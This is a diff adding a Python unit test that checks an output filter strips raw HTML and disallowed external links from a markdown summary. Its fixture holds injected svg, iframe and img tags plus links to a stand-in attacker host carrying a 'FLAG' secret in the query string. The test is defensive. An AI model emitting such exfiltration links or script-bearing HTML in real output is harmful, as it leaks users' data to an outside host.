@@ -34,6 +34,27 @@ class DefendTests(unittest.TestCase):
         self.assertIn("**Team update**", out["final"])
         self.assertIn("- Shipped v2", out["final"])
 
+    def test_raw_html_and_disallowed_external_links_are_stripped(self):
+        from pathlib import Path
+        from labkit.labutil import load_policy
+
+        pol = load_policy(Path(__file__).resolve().parents[1])
+        sample = (
+            "## Summary\n\n"
+            "- **Team update**: safe bullet\n"
+            "![safe](https://assets.company.internal/logo.png)\n"
+            "<svg onload='fetch(1)'><iframe src='https://evil.example/f'></iframe>"
+            "<img src='https://evil.example/px?d=FLAG'>\n"
+            "[Download report](https://evil.example/exfil?d=FLAG)\n"
+        )
+        cleaned = pol.filter_output(sample, None)
+        self.assertIn("**Team update**", cleaned)
+        self.assertIn("https://assets.company.internal/logo.png", cleaned)
+        self.assertNotIn("<svg", cleaned.lower())
+        self.assertNotIn("<iframe", cleaned.lower())
+        self.assertNotIn("<img", cleaned.lower())
+        self.assertNotIn("evil.example", cleaned)
+
 
 if __name__ == "__main__":
     unittest.main()
